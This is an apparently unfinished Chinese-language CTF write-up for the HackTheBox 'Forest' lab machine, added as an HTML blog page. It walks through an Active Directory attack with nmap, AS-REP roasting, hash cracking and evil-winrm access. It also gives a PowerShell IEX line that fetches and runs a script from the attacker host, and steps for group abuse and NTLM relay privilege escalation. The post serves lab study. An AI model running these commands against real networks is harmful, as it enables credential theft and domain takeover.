@@ -1,0 +1,418 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+<meta name="viewport" content="width=device-width">
+<meta name="theme-color" content="#f6f7f4" media="(prefers-color-scheme: light)">
+<meta name="theme-color" content="#080b0a" media="(prefers-color-scheme: dark)"><meta name="generator" content="Hexo 7.3.0">
+
+  <link rel="apple-touch-icon" sizes="180x180" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="32x32" href="/images/favicon.svg">
+  <link rel="icon" type="image/png" sizes="16x16" href="/images/favicon.svg">
+  <link rel="mask-icon" href="/images/favicon.svg" color="#f6f7f4">
+
+<link rel="stylesheet" href="/css/main.css">
+
+
+
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/7.0.0/css/all.min.css" integrity="sha256-VHqXKFhhMxcpubYf9xiWdCiojEbY9NexQ4jh8AxbvcM=" crossorigin="anonymous">
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.css" integrity="sha256-mdaMxrItEW6hMIVJJNPKuX0B7KCSJQVEv3mVY4N2we4=" crossorigin="anonymous">
+
+<script class="next-config" data-name="main" type="application/json">{"hostname":"owefsad.github.io","root":"/","images":"/images","scheme":"Gemini","darkmode":true,"version":"8.29.0","exturl":false,"sidebar":{"position":"right","width_expanded":320,"width_dual_column":260,"display":"post","padding":18,"offset":12},"hljswrap":true,"codeblock":{"theme":{"light":"stackoverflow-dark","dark":"stackoverflow-dark"},"prism":{"light":"prism","dark":"prism-dark"},"copy_button":{"enable":true,"style":"flat"},"fold":{"enable":false,"height":500},"language":true},"bookmark":{"enable":false,"color":"#222","save":"auto"},"mediumzoom":false,"lazyload":false,"pangu":false,"comments":{"style":"tabs","active":"utterances","storage":true,"lazyload":false,"nav":null,"activeClass":"utterances"},"stickytabs":false,"motion":{"enable":false,"async":false,"duration":200,"transition":{"menu_item":"fadeInDown","post_block":"fadeIn","post_header":"fadeInDown","post_body":"fadeInDown","coll_header":"fadeInLeft","sidebar":"fadeInUp"}},"i18n":{"placeholder":"搜索...","empty":"没有找到任何搜索结果：${query}","hits_time":"找到 ${hits} 个搜索结果（用时 ${time} 毫秒）","hits":"找到 ${hits} 个搜索结果"}}</script><script src="/js/config.js" defer></script>
+
+    <meta name="description" content="简介">
+<meta property="og:type" content="article">
+<meta property="og:title" content="Htb-Windows-Forest">
+<meta property="og:url" content="https://owefsad.github.io/htb-windows-Forest.html">
+<meta property="og:site_name" content="owefsad">
+<meta property="og:description" content="简介">
+<meta property="og:locale" content="zh_CN">
+<meta property="article:published_time" content="2019-12-12T13:52:36.000Z">
+<meta property="article:modified_time" content="2026-12-02T14:01:51.812Z">
+<meta property="article:author" content="owefsad">
+<meta property="article:tag" content="应用安全,ApplicationSecurity,IAST,SAST,RASP,安全研究,零信任">
+<meta name="twitter:card" content="summary">
+
+
+<link rel="canonical" href="https://owefsad.github.io/htb-windows-Forest.html">
+
+
+<script class="next-config" data-name="page" type="application/json">{"sidebar":"","isHome":false,"isPost":true,"lang":"zh-CN","comments":true,"permalink":"https://owefsad.github.io/htb-windows-Forest.html","path":"htb-windows-Forest.html","title":"Htb-Windows-Forest"}</script>
+
+<script class="next-config" data-name="calendar" type="application/json">""</script>
+<title>Htb-Windows-Forest | owefsad</title>
+  
+
+  <script src="/js/third-party/analytics/baidu-analytics.js" defer></script>
+  <script async src="https://hm.baidu.com/hm.js?2a72b138b6ef81ae123fcd18e91fa843"></script>
+
+
+
+
+
+
+
+  
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/fancyapps-ui/6.1.14/fancybox/fancybox.umd.js" integrity="sha256-QnJV4HT5r8i89ovZGRD86iynZqHerEbT2xt69vDM36I=" crossorigin="anonymous" defer></script>
+<script src="/js/utils.js" defer></script><script src="/js/sidebar.js" defer></script><script src="/js/next-boot.js" defer></script>
+
+  
+
+
+
+  <script src="/js/third-party/fancybox.js" defer></script>
+
+
+
+  
+
+
+
+
+<script class="theme-init">
+  (function () {
+    try {
+      var mode = localStorage.getItem('site-theme');
+      if (!mode) {
+        mode = window.matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+      }
+      document.documentElement.setAttribute('data-theme', mode);
+      document.documentElement.style.colorScheme = mode;
+    } catch (e) {}
+  })();
+</script>
+
+  <noscript>
+    <link rel="stylesheet" href="/css/noscript.css">
+  </noscript>
+</head>
+
+<body itemscope itemtype="http://schema.org/WebPage">
+  <div class="headband"></div>
+
+  <main class="main">
+    <div class="column">
+      <header class="header" itemscope itemtype="http://schema.org/WPHeader"><div class="site-brand-container">
+  <div class="site-nav-toggle">
+    <div class="toggle" aria-label="切换导航栏" role="button">
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+        <span class="toggle-line"></span>
+    </div>
+  </div>
+
+  <div class="site-meta">
+
+    <a href="/" class="brand" rel="start">
+      <i class="logo-line"></i>
+      <p class="site-title">owefsad</p>
+      <i class="logo-line"></i>
+    </a>
+      <p class="site-subtitle" itemprop="description">应用安全研究笔记</p>
+  </div>
+
+  <div class="site-nav-right">
+    <div class="toggle popup-trigger" aria-label="搜索" role="button">
+    </div>
+  </div>
+</div>
+
+
+
+<nav class="site-nav">
+  <ul class="main-menu menu"><li class="menu-item menu-item-home"><a href="/" rel="section">首页</a></li><li class="menu-item menu-item-archives"><a href="/archives/" rel="section">归档</a></li><li class="menu-item menu-item-categories"><a href="/categories/" rel="section">分类</a></li><li class="menu-item menu-item-tags"><a href="/tags/" rel="section">标签</a></li><li class="menu-item menu-item-about"><a href="/resume/" rel="section">关于</a></li>
+  </ul>
+</nav>
+
+
+
+
+</header>
+        
+  
+  <aside class="sidebar">
+
+    <div class="sidebar-inner sidebar-nav-active sidebar-toc-active">
+      <ul class="sidebar-nav">
+        <li class="sidebar-nav-toc">
+          文章目录
+        </li>
+        <li class="sidebar-nav-overview">
+          站点概览
+        </li>
+      </ul>
+
+      <div class="sidebar-panel-container">
+        <!--noindex-->
+        <div class="post-toc-wrap sidebar-panel">
+            <div class="post-toc animated"><ol class="nav"><li class="nav-item nav-level-3"><a class="nav-link" href="#%E4%BF%A1%E6%81%AF%E6%94%B6%E9%9B%86"><span class="nav-number">1.</span> <span class="nav-text">信息收集</span></a></li></ol></div>
+        </div>
+        <!--/noindex-->
+
+        <div class="site-overview-wrap sidebar-panel">
+          <div class="site-author animated" itemprop="author" itemscope itemtype="http://schema.org/Person">
+    <img class="site-author-image" itemprop="image" alt="owefsad"
+      src="/uploads/avatar.svg">
+  <p class="site-author-name" itemprop="name">owefsad</p>
+  <div class="site-description" itemprop="description">分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具</div>
+</div>
+<div class="site-state-wrap animated">
+  <nav class="site-state">
+      <div class="site-state-item site-state-posts">
+        <a href="/archives/">
+          <span class="site-state-item-count">94</span>
+          <span class="site-state-item-name">日志</span>
+        </a>
+      </div>
+      <div class="site-state-item site-state-categories">
+          <a href="/categories/">
+        <span class="site-state-item-count">7</span>
+        <span class="site-state-item-name">分类</span></a>
+      </div>
+      <div class="site-state-item site-state-tags">
+          <a href="/tags/">
+        <span class="site-state-item-count">177</span>
+        <span class="site-state-item-name">标签</span></a>
+      </div>
+  </nav>
+</div>
+  <div class="links-of-author animated">
+      <span class="links-of-author-item">
+        <a href="https://github.com/owefsad" title="GitHub → https:&#x2F;&#x2F;github.com&#x2F;owefsad" rel="noopener me" target="_blank"><i class="fab fa-github fa-fw"></i>GitHub</a>
+      </span>
+      <span class="links-of-author-item">
+        <a href="mailto:1547147759@gmail.com" title="E-Mail → mailto:1547147759@gmail.com" rel="noopener me" target="_blank"><i class="fa fa-envelope fa-fw"></i>E-Mail</a>
+      </span>
+  </div>
+
+        </div>
+      </div>
+    </div>
+
+    
+  </aside>
+
+
+    </div>
+
+    <div class="main-inner post posts-expand">
+
+
+  
+
+
+<div class="post-block">
+  
+  
+
+  <article itemscope itemtype="http://schema.org/Article" class="post-content" lang="zh-CN">
+    <link itemprop="mainEntityOfPage" href="https://owefsad.github.io/htb-windows-Forest.html">
+
+    <span hidden itemprop="author" itemscope itemtype="http://schema.org/Person">
+      <meta itemprop="image" content="/uploads/avatar.svg">
+      <meta itemprop="name" content="owefsad">
+    </span>
+
+    <span hidden itemprop="publisher" itemscope itemtype="http://schema.org/Organization">
+      <meta itemprop="name" content="owefsad">
+      <meta itemprop="description" content="分享安全、AI漏洞分析、漏洞研究、技术分享、开源工具">
+    </span>
+
+    <span hidden itemprop="post" itemscope itemtype="http://schema.org/CreativeWork">
+      <meta itemprop="name" content="Htb-Windows-Forest | owefsad">
+      <meta itemprop="description" content="">
+    </span>
+      <header class="post-header">
+        <h1 class="post-title" itemprop="name headline">
+          Htb-Windows-Forest
+        </h1>
+
+        <div class="post-meta-container">
+          <div class="post-meta">
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-calendar"></i>
+      </span>
+      <span class="post-meta-item-text">发表于</span>
+
+      <time title="创建时间：2019-12-12 21:52:36" itemprop="dateCreated datePublished" datetime="2019-12-12T21:52:36+08:00">2019-12-12</time>
+    </span>
+    <span class="post-meta-item">
+      <span class="post-meta-item-icon">
+        <i class="far fa-folder"></i>
+      </span>
+      <span class="post-meta-item-text">分类于</span>
+        <span itemprop="about" itemscope itemtype="http://schema.org/Thing">
+          <a href="/categories/CTF/" itemprop="url" rel="index"><span itemprop="name">CTF</span></a>
+        </span>
+    </span>
+
+  
+</div>
+
+        </div>
+      </header>
+
+    
+    
+    
+    <div class="post-body" itemprop="articleBody"><p>简介</p>
+<span id="more"></span>
+
+<h3 id="信息收集"><a href="#信息收集" class="headerlink" title="信息收集"></a>信息收集</h3><p><strong>端口扫描</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br></pre></td><td class="code"><pre><span class="line">$ nmap -sC -sV -p53,88,135,139,445,464,593,636,3268,3269,5985,9389,47001,49664,49665,49666,49670,49676,49677,49684,49695,49714 --script=vuln -oA scan/Forest-vuln 10.10.10.161</span><br><span class="line"><span class="comment"># Nmap 7.70 scan initiated Thu Dec 12 21:33:22 2019 as: nmap -sC -sV -p53,88,135,139,445,464,593,636,3268,3269,5985,9389,47001,49664,49665,49666,49670,49676,49677,49684,49695,49714 --script=vuln -oA scan/Forest-vuln 10.10.10.161</span></span><br><span class="line">Pre-scan script results:</span><br><span class="line">| broadcast-avahi-dos:</span><br><span class="line">|   Discovered hosts:</span><br><span class="line">|     224.0.0.251</span><br><span class="line">|   After NULL UDP avahi packet DoS (CVE-2011-1002).</span><br><span class="line">|_  Hosts are all up (not vulnerable).</span><br><span class="line">Nmap scan report <span class="keyword">for</span> forest.htb (10.10.10.161)</span><br><span class="line">Host is up (0.29s latency).</span><br><span class="line"></span><br><span class="line">PORT      STATE SERVICE      VERSION</span><br><span class="line">53/tcp    open  domain?</span><br><span class="line">| fingerprint-strings:</span><br><span class="line">|   DNSVersionBindReqTCP:</span><br><span class="line">|     version</span><br><span class="line">|_    <span class="built_in">bind</span></span><br><span class="line">88/tcp    open  kerberos-sec Microsoft Windows Kerberos (server <span class="keyword">time</span>: 2019-12-12 13:40:57Z)</span><br><span class="line">135/tcp   open  msrpc        Microsoft Windows RPC</span><br><span class="line">139/tcp   open  netbios-ssn  Microsoft Windows netbios-ssn</span><br><span class="line">445/tcp   open  microsoft-ds Microsoft Windows Server 2008 R2 - 2012 microsoft-ds (workgroup: HTB)</span><br><span class="line">464/tcp   open  kpasswd5?</span><br><span class="line">593/tcp   open  ncacn_http   Microsoft Windows RPC over HTTP 1.0</span><br><span class="line">636/tcp   open  tcpwrapped</span><br><span class="line">|_ssl-ccs-injection: No reply from server (TIMEOUT)</span><br><span class="line">|_sslv2-drown:</span><br><span class="line">3268/tcp  open  ldap         Microsoft Windows Active Directory LDAP (Domain: htb.local, Site: Default-First-Site-Name)</span><br><span class="line">|_sslv2-drown:</span><br><span class="line">3269/tcp  open  tcpwrapped</span><br><span class="line">|_ssl-ccs-injection: No reply from server (TIMEOUT)</span><br><span class="line">|_sslv2-drown:</span><br><span class="line">5985/tcp  open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span><br><span class="line">|_http-csrf: Couldn<span class="string">&#x27;t find any CSRF vulnerabilities.</span></span><br><span class="line"><span class="string">|_http-dombased-xss: Couldn&#x27;</span>t find any DOM based XSS.</span><br><span class="line">|_http-server-header: Microsoft-HTTPAPI/2.0</span><br><span class="line">|_http-stored-xss: Couldn<span class="string">&#x27;t find any stored XSS vulnerabilities.</span></span><br><span class="line"><span class="string">9389/tcp  open  mc-nmf       .NET Message Framing</span></span><br><span class="line"><span class="string">47001/tcp open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)</span></span><br><span class="line"><span class="string">|_http-csrf: Couldn&#x27;</span>t find any CSRF vulnerabilities.</span><br><span class="line">|_http-dombased-xss: Couldn<span class="string">&#x27;t find any DOM based XSS.</span></span><br><span class="line"><span class="string">|_http-server-header: Microsoft-HTTPAPI/2.0</span></span><br><span class="line"><span class="string">|_http-stored-xss: Couldn&#x27;</span>t find any stored XSS vulnerabilities.</span><br><span class="line">|_http-vuln-cve2014-3704: ERROR: Script execution failed (use -d to debug)</span><br><span class="line">49664/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49665/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49666/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49670/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49676/tcp open  ncacn_http   Microsoft Windows RPC over HTTP 1.0</span><br><span class="line">49677/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49684/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49695/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">49714/tcp open  msrpc        Microsoft Windows RPC</span><br><span class="line">1 service unrecognized despite returning data. If you know the service/version, please submit the following fingerprint at https://nmap.org/cgi-bin/submit.cgi?new-service :</span><br><span class="line">SF-Port53-TCP:V=7.70%I=7%D=12/12%Time=5DF241D3%P=x86_64-apple-darwin17.3.0</span><br><span class="line">SF:%r(DNSVersionBindReqTCP,20,<span class="string">&quot;\0\x1e\0\x06\x81\x04\0\x01\0\0\0\0\0\0\x07v</span></span><br><span class="line"><span class="string">SF:ersion\x04bind\0\0\x10\0\x03&quot;</span>);</span><br><span class="line">Service Info: Host: FOREST; OS: Windows; CPE: cpe:/o:microsoft:windows</span><br><span class="line"></span><br><span class="line">Host script results:</span><br><span class="line">|_smb-vuln-ms10-054: <span class="literal">false</span></span><br><span class="line">|_smb-vuln-ms10-061: NT_STATUS_ACCESS_DENIED</span><br><span class="line"></span><br><span class="line">Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .</span><br><span class="line"><span class="comment"># Nmap done at Thu Dec 12 21:52:39 2019 -- 1 IP address (1 host up) scanned in 1156.80 seconds</span></span><br></pre></td></tr></table></figure>
+<p>Namp发现开发非常多的msrpc服务，还有ldap等，端口太多一时无法下手，先从SMB协议入手，找一下共享上的问题。</p>
+<p><strong>smb检查</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ enum4linux 10.10.10.161</span><br></pre></td></tr></table></figure>
+<p>发现该机器位于域内发现两个域HTB、Builtin、存在Administrator、Guest、krbtgt、sebastien、lucinda、svc-alfresco、andy、mark、santi用户、sebastien，结合ldapuserenum.py查询发现用户均存在</p>
+<p>尝试ldapdomaindump，失败</p>
+<p>在forume张找到tips: <code>Try to use impacket G********S.py to get the hash.</code>，查看impacket中匹配的工具：<br>GetADUsers.py、GetNPUsers.py、GetUserSPNs.py，找到可用工具GetNPUsers.py：</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">$ GetNPUsers.py  HTB/ -no-pass -usersfile users.txt -dc-ip 10.10.10.161</span><br><span class="line">Impacket v0.9.21-dev - Copyright 2019 SecureAuth Corporation</span><br><span class="line"></span><br><span class="line">[-] User Administrator doesn<span class="string">&#x27;t have UF_DONT_REQUIRE_PREAUTH set</span></span><br><span class="line"><span class="string">[-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)</span></span><br><span class="line"><span class="string">[-] Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)</span></span><br><span class="line"><span class="string">[-] User sebastien doesn&#x27;</span>t have UF_DONT_REQUIRE_PREAUTH <span class="built_in">set</span></span><br><span class="line">[-] User lucinda doesn<span class="string">&#x27;t have UF_DONT_REQUIRE_PREAUTH set</span></span><br><span class="line"><span class="string">$krb5asrep$23$svc-alfresco@HTB:16bc5d76d80496359fc7671d2ecd1c4b$1399af139dca1ce7ed94df93191182777e221cd02490d48189ea28a325e75d9d3e8aaa8cfd4564fa44ed95c749f3d8b2822385e28a391a982ecca98cb53d8b431dd892ebfcf600766826baaefe8a14cfe55a24273067dc44b9c17417c23a0d0e89a3180db67c18081fee300523f7c426c7d91a8858b36fbcd717f732776ba612d6b762ad0b2620c59e9c755c77d656a5bcd28a1bea2aeeb20eb6c0ac294c83dfa29db77bddd2ea079102f64bae4cfbf47fbf90051744fdf9169fa6f980a999b71015010fab15bb2db8df0403931f2750391800ef1835cbb9f3a44bb6aacc566f</span></span><br><span class="line"><span class="string">[-] User andy doesn&#x27;</span>t have UF_DONT_REQUIRE_PREAUTH <span class="built_in">set</span></span><br><span class="line">[-] User mark doesn<span class="string">&#x27;t have UF_DONT_REQUIRE_PREAUTH set</span></span><br><span class="line"><span class="string">[-] User santi doesn&#x27;</span>t have UF_DONT_REQUIRE_PREAUTH <span class="built_in">set</span></span><br></pre></td></tr></table></figure>
+
+<p>找到sac-alfresco用户的TGT凭证。<code>GetNPUsers.py</code>将尝试为那些设置了属性“不需要<code>Kerberos</code>预身份验证”（<code>UF_DONT_REQUIRE_PREAUTH</code>）的用户列出并获取<code>TGT</code>。 对于具有这种配置的那些用户，将生成<code>John The Ripper</code>输出，可直接通过john进行破解。</p>
+<p><strong>crack TGT</strong></p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Rubues破解</span></span><br><span class="line">$ .\Rubeus.exe asreproast /format:hashcat /outfile:hashes.asreproast</span><br><span class="line"><span class="comment"># john破解</span></span><br><span class="line">$ john --wordlist=passwords_kerb.txt hashes.asreproast</span><br><span class="line"><span class="comment"># hashcat破解</span></span><br><span class="line">$ hashcat -m 18200 --force -a 0 hashes.asreproast passwords_kerb.txt</span><br><span class="line"></span><br><span class="line">$krb5asrep$23<span class="variable">$svc</span>-alfresco@HTB:16bc5d76d80496359fc7671d2ecd1c4b<span class="variable">$1399af139dca1ce7ed94df93191182777e221cd02490d48189ea28a325e75d9d3e8aaa8cfd4564fa44ed95c749f3d8b2822385e28a391a982ecca98cb53d8b431dd892ebfcf600766826baaefe8a14cfe55a24273067dc44b9c17417c23a0d0e89a3180db67c18081fee300523f7c426c7d91a8858b36fbcd717f732776ba612d6b762ad0b2620c59e9c755c77d656a5bcd28a1bea2aeeb20eb6c0ac294c83dfa29db77bddd2ea079102f64bae4cfbf47fbf90051744fdf9169fa6f980a999b71015010fab15bb2db8df0403931f2750391800ef1835cbb9f3a44bb6aacc566f</span>:s3rvice</span><br></pre></td></tr></table></figure>
+
+<p>拿到用户名密码：HTB&#x2F;svc-alfresco s3rvice。</p>
+<p>**user:**svc-alfresco</p>
+<p>通过smbmap查看可以访问的共享信息</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">owef@owefsad:~$ smbmap -u  <span class="string">&#x27;svc-alfresco&#x27;</span> -p <span class="string">&#x27;s3rvice&#x27;</span> -d HTB  -H 10.10.10.161</span><br><span class="line">[+] Finding open SMB ports....</span><br><span class="line">[+] User SMB session established on 10.10.10.161...</span><br><span class="line">[+] IP: 10.10.10.161:445	Name: forest.htb</span><br><span class="line">	Disk                                                  	Permissions	Comment</span><br><span class="line">	----                                                  	-----------	-------</span><br><span class="line">	ADMIN$                                            	NO ACCESS	Remote Admin</span><br><span class="line">	C$                                                	NO ACCESS	Default share</span><br><span class="line">	&lt; ... &gt;</span><br><span class="line">	IPC$                                              	READ ONLY	Remote IPC</span><br><span class="line">	NETLOGON                                          	READ ONLY	Logon server share</span><br><span class="line">	SYSVOL                                            	READ ONLY	Logon server share</span><br></pre></td></tr></table></figure>
+
+<p>通过smbclient查看可以具体的文件信息</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$ smbclient.py HTB/svc-alfresco@10.10.10.161/SYSVOl</span><br></pre></td></tr></table></figure>
+
+
+
+<p>通过evil-winrm登陆47001端口，获取user.txt</p>
+<figure class="highlight powershell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$</span> evil<span class="literal">-winrm</span> <span class="literal">-i</span> <span class="number">10.10</span>.<span class="number">10.161</span> <span class="literal">-u</span> <span class="string">&#x27;svc-alfresco&#x27;</span></span><br><span class="line">*Evil<span class="literal">-WinRM</span>* <span class="built_in">PS</span> C:\Users\svc<span class="literal">-alfresco</span>&gt; net user svc<span class="literal">-alfresco</span></span><br><span class="line">User name                    svc<span class="literal">-alfresco</span></span><br><span class="line">Full Name                    svc<span class="literal">-alfresco</span></span><br><span class="line">Comment</span><br><span class="line">User<span class="string">&#x27;s comment</span></span><br><span class="line"><span class="string">Country/region code          000 (System Default)</span></span><br><span class="line"><span class="string">Account active               Yes</span></span><br><span class="line"><span class="string">Account expires              Never</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Password last set            1/22/2020 2:54:31 AM</span></span><br><span class="line"><span class="string">Password expires             Never</span></span><br><span class="line"><span class="string">Password changeable          1/23/2020 2:54:31 AM</span></span><br><span class="line"><span class="string">Password required            Yes</span></span><br><span class="line"><span class="string">User may change password     Yes</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Workstations allowed         All</span></span><br><span class="line"><span class="string">Logon script</span></span><br><span class="line"><span class="string">User profile</span></span><br><span class="line"><span class="string">Home directory</span></span><br><span class="line"><span class="string">Last logon                   9/23/2019 3:09:47 AM</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Logon hours allowed          All</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Local Group Memberships</span></span><br><span class="line"><span class="string">Global Group memberships     *Domain Users         *Service Accounts</span></span><br><span class="line"><span class="string">The command completed successfully.</span></span><br></pre></td></tr></table></figure>
+
+
+
+<p><strong>PowereUp尝试提权</strong></p>
+<figure class="highlight dart"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">IEX (<span class="title class_">New</span>-<span class="title class_">Object</span> <span class="title class_">Net</span>.<span class="title class_">WebClient</span>).<span class="title class_">DownloadString</span>(<span class="string">&quot;http://10.10.15.46/PowerUp.ps1&quot;</span>)</span><br></pre></td></tr></table></figure>
+
+
+
+<p>&#x2F;&#x2F;10.10.10.161&#x2F;SYSVOL</p>
+<p>Exchange Windows Permissions</p>
+<ul>
+<li>HTB\Exchange</li>
+</ul>
+<p>net user owef Forest.htb1 &#x2F;add &#x2F;domain</p>
+<p>net group “Exchange Windows Permissions” owef &#x2F;add</p>
+<p>net group “Exchange Windows Permissions” svc-alfresco &#x2F;add</p>
+<p>net group “domain controllers” &#x2F;domain</p>
+<figure class="highlight sh"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br></pre></td><td class="code"><pre><span class="line">*Evil-WinRM* PS C:\Users\svc-alfresco\Documents&gt; net group</span><br><span class="line"></span><br><span class="line">Group Accounts <span class="keyword">for</span> \\</span><br><span class="line"></span><br><span class="line">-------------------------------------------------------------------------------</span><br><span class="line">*<span class="variable">$D31000</span>-NSEL5BRJ63V7</span><br><span class="line">*Cloneable Domain Controllers</span><br><span class="line">*Compliance Management</span><br><span class="line">*Delegated Setup</span><br><span class="line">*Discovery Management</span><br><span class="line">*DnsUpdateProxy</span><br><span class="line">*Domain Admins																	- 无权限</span><br><span class="line">*Domain Computers</span><br><span class="line">*Domain Controllers</span><br><span class="line">*Domain Guests</span><br><span class="line">*Domain Users</span><br><span class="line">*Enterprise Admins</span><br><span class="line">*Enterprise Key Admins</span><br><span class="line">*Enterprise Read-only Domain Controllers</span><br><span class="line">*Exchange Servers</span><br><span class="line">*Exchange Trusted Subsystem</span><br><span class="line">*Exchange Windows Permissions										- 有权限</span><br><span class="line">*ExchangeLegacyInterop</span><br><span class="line">*Group Policy Creator Owners</span><br><span class="line">*Help Desk</span><br><span class="line">*Hygiene Management</span><br><span class="line">*Key Admins</span><br><span class="line">*Managed Availability Servers</span><br><span class="line">*Organization Management</span><br><span class="line">*Privileged IT Accounts</span><br><span class="line">*Protected Users</span><br><span class="line">*Public Folder Management</span><br><span class="line">*Read-only Domain Controllers</span><br><span class="line">*Recipient Management</span><br><span class="line">*Records Management</span><br><span class="line">*Schema Admins</span><br><span class="line">*Security Administrator</span><br><span class="line">*Security Reader</span><br><span class="line">*Server Management</span><br><span class="line">*Service Accounts</span><br><span class="line">*<span class="built_in">test</span></span><br><span class="line">*UM Management</span><br><span class="line">*View-Only Organization Management</span><br></pre></td></tr></table></figure>
+
+
+
+<figure class="highlight nginx"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="attribute">python</span> privexchange.py -ah <span class="number">10.10.10.161</span> <span class="number">10.10.10.161</span> -u svc-alfresco -d HTB</span><br><span class="line"></span><br><span class="line">ntlmrelayx.py -t ldap://10.10.10.161 -P  --escalate-user svc-alfresco</span><br></pre></td></tr></table></figure>
+    </div>
+
+    
+    
+    
+
+    <footer class="post-footer">
+
+        
+
+          <div class="post-nav">
+            <div class="post-nav-item">
+                <a href="/HTB-Windows-Legacy.html" rel="prev" title="HTB Windows Legacy">
